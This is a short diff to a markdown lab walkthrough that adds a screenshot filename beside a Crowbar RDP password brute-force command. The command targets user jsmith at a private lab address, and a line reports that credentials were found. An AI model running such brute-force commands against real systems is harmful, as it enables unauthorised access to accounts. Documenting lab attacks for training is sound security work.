@@ -44,7 +44,7 @@ From Kali, using [Crowbar](https://github.com/galkan/crowbar) with a trimmed `ro
 crowbar -b rdp -u jsmith -C passwords.txt -s 192.168.139.30/32
 ```
 
-![Crowbar RDP brute-force success](screenshots/)
+![Crowbar RDP brute-force success](screenshots/crowbar-success.png)
 
 Crowbar found the correct credentials (`jsmith:`) on this run.
 
